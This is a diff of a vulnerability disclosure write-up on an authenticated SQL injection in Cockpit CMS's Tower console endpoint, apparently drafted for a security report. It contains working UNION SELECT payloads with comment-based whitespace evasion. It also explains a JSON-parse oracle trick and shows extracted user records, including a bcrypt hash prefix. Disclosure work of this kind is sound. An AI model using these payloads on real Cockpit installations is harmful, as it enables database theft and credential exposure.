@@ -1,6 +1,7 @@
 # Cockpit CMS: SQL Injection via Tower Console Endpoint
 
 
+## Root Cause
 
 ![FixMongoLiteCollectionJson.php source code](../evidence/image1.png)
 
@@ -39,37 +40,90 @@ protected function execute(InputInterface $input, OutputInterface $output): int 
 
 ```
 
-$collection goes straight into the query string. Table names can’t be bound as prepared-statement parameters, so you have to validate or quote them yourself. Something like this works as an argument
+The <collection> argument receives no equivalent validation. It is passed into a SQL statement unescaped, allowing an attacker to break out of the intended collection-name context and inject arbitrary SQL via UNION SELECT, SQL comments (--), and inline comment tokens (/**/) used to avoid whitespace-based filtering.
 
-Let's Test it, first payload:
+In this instance, system.sqlite itself was found to contain both the users and api_keys tables, so the single-database constraint did not meaningfully limit impact.
 
-```
-{"command":"tower system:fix-mongolite-collection-json system log;SELECT/**/'SQLI_CONFIRMED_7f3a'--"}
-```
+## The "Malformed JSON" Oracle
 
-![FixMongoLiteCollectionJson.php source code](../evidence/image3.png)
+The system:fix-mongolite-collection-json command is a diagnostic tool intended to scan a collection's underlying SQLite rows and flag any that fail to parse as valid JSON (likely to catch data corruption). This behavior was repurposed as a data-exfiltration oracle:
+	• Any SQL-injected value that is not valid JSON (e.g. table names, schema text, SQL error strings) fails the tool's internal JSON parse check, is classified as "malformed," and is echoed back in the response (first 100 characters).
+	• Rows holding valid JSON (i.e. real application data, such as a user document) parse successfully and are therefore not echoed, the tool reports "No malformed JSON found," even though the row was actually read.
+	• This was bypassed by concatenating a single invalid character onto the row value in SQL (document || 'x'), which deliberately breaks JSON parsing for that value, causing the full (now-corrupted-by-one-character) document to be echoed via the same "malformed" branch.
+This quirk is not a separate vulnerability, it is a side effect of the diagnostic tool's own error handling, incidentally exploited here as the exfiltration channel for the underlying SQL injection. It is documented because it is what makes full-row extraction possible through this specific command, and is worth being aware of if the command is retained after a SQLi fix.
+
+
+## Proof of Concept
+
+All requests sent as authenticated superadmin, with a valid session cookie and X-CSRF-TOKEN header, to POST /system/tower/exec (Content-Type: application/json).
+
+### Step 1: Confirm injection / column count
 
 ```
 {"command":"tower system:fix-mongolite-collection-json system log/**/WHERE/**/1=0/**/UNION/**/SELECT/**/1,'SQLI_CONFIRMED_7f3a{'--"}
 ```
 
-![FixMongoLiteCollectionJson.php source code](../evidence/image4.png)
+Request & response in burp:
+![Request & response in burp:](../evidence/image2.png)
 
 
-Extracting data:
+Response confirmed the injected marker string was echoed back as a "malformed" row, proving the UNION executed server-side.
+
+### Step 2:  Enumerate tables in system.sqlite
+
+```
+{"command":"tower system:fix-mongolite-collection-json system log/**/WHERE/**/1=0/**/UNION/**/SELECT/**/1,name/**/FROM/**/sqlite_master/**/WHERE/**/type='table'--"}
+```
+![Tables Enumeration](../evidence/image3.png)
+
+
+### Step 3: Attempt pivot to a different database file
+
+```
+{"command":"tower system:fix-mongolite-collection-json accounts users;SELECT/**/'PIVOT_TEST_9f2c'--"}
+```
+
+Response: "Database 'accounts.sqlite' not found!", confirms the database argument is validated, bounding this injection to explicitly valid .sqlite files.
+
+### Step 4: Retrieve schema for users
+
+```
+{"command":"tower system:fix-mongolite-collection-json system log/**/WHERE/**/1=0/**/UNION/**/SELECT/**/1,sql/**/FROM/**/sqlite_master/**/WHERE/**/name='users'--"}
+```
+
+![User Schema](../evidence/image4.png)
+
+Returned: CREATE TABLE \users` ( id INTEGER PRIMARY KEY AUTOINCREMENT, document TEXT )`.
+
+
+### Step 5: Extract users.document (initial attempt, suppressed by the oracle)
+
+```
+{"command":"tower system:fix-mongolite-collection-json system log/**/WHERE/**/1=0/**/UNION/**/SELECT/**/1,document/**/FROM/**/users--"}
+```
+
+![User Document](../evidence/image5.png)
+
+Returned: "Scanned 3 rows. No malformed JSON found.", rows were read, but suppressed because the data is valid JSON (see Section 4).
+
+
+### Step 6: Bypass the oracle by corrupting JSON syntax via SQL concatenation
 
 ```
 {"command":"tower system:fix-mongolite-collection-json system log/**/WHERE/**/1=0/**/UNION/**/SELECT/**/1,document||'x'/**/FROM/**/users--"}
 ```
 
-returns:
+![User Document](../evidence/image6.png)
 
+Returned all 3 user documents (first 100 characters each), including:
 ```
-{"success":true,"output":"Scanning 'log\/**\/WHERE\/**\/1=0\/**\/UNION\/**\/SELECT\/**\/1,document||'x'\/**\/FROM\/**\/users--' collection in system.sqlite...\r\n[!] FOUND MALFORMED JSON at rowid: 1\r\n    Error: Syntax error\r\n    Content (first 100 chars): {\"active\":true,\"user\":\"admin\",\"name\":\"Admin\",\"email\":\"admin@test.com\",\"password\":\"$2y$12$RGJ9NDLtX6p\r\n[!] FOUND MALFORMED JSON at rowid: 1\r\n    Error: Syntax error\r\n    Content (first 100 chars): {\"active\":true,\"user\":\"test\",\"email\":\"test@user.local\",\"role\":\"admin\",\"theme\":\"auto\",\"i18n\":\"en\",\"_m\r\n[!] FOUND MALFORMED JSON at rowid: 1\r\n    Error: Syntax error\r\n    Content (first 100 chars): {\"active\":true,\"user\":\"user\",\"email\":\"user@cockpit.local\",\"role\":\"member\",\"theme\":\"auto\",\"i18n\":\"en\"\r\n\r\nScanned 3 rows.\r\nFound 3 bad row(s).\r\n\r\nTo delete these rows, run:\r\nphp cockpit system:fix-mongolite-collection --fix"}
+{"active":true,"user":"admin","name":"Admin","email":"admin@test.com","password":"$2y$12$RGJ9NDLtX6p...
+{"active":true,"user":"test","email":"test@user.local","role":"admin","theme":"auto","i18n":"en","_m...
+{"active":true,"user":"user","email":"user@cockpit.local","role":"member","theme":"auto","i18n":"en"...
 ```
+This confirms retrieval of the bcrypt password hash prefix for the admin account, and confirms all three test accounts' documents are fully readable this way.
 
-![FixMongoLiteCollectionJson.php source code](../evidence/image5.png)
+![User Document](../evidence/image7.png)
 
-![FixMongoLiteCollectionJson.php source code](../evidence/image6.png)
 
 
